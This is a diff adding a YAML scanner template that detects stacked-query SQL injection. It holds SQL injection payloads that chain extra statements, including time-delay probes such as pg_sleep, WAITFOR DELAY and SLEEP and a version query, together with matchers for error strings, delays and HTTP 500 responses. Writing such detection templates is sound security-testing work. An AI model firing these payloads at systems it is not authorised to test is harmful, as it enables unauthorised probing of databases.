@@ -1,0 +1,39 @@
+id: sqli-stacked-queries
+
+info:
+  name: 'SQL Injection — Stacked Queries (Multi-Statement)'
+  severity: 'critical'
+  description: |
+    세미콜론(;)으로 다중 SQL 명령을 연속 실행하는 Stacked Queries 탐지.
+    MSSQL·PostgreSQL에서 주로 가능하며 DDL/DML 임의 실행 위험.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field', 'cookie']
+
+payloads:
+  - "1; SELECT 1--"
+  - "1; SELECT @@version--"
+  - "'; SELECT pg_sleep(5)--"
+  - "1; WAITFOR DELAY '0:0:5'--"
+  - "1; SELECT SLEEP(5)--"
+  - "1'; SELECT SLEEP(5)--"
+  - "1; SELECT 1 FROM dual--"         # Oracle
+  - "1; SELECT 1 FROM SYSIBM.SYSDUMMY1--"  # DB2
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'incorrect syntax near'
+      - 'ora-'
+      - 'syntax error'
+
+  - type: time
+    delay: 5
+
+  - type: status
+    status:
+      - 500
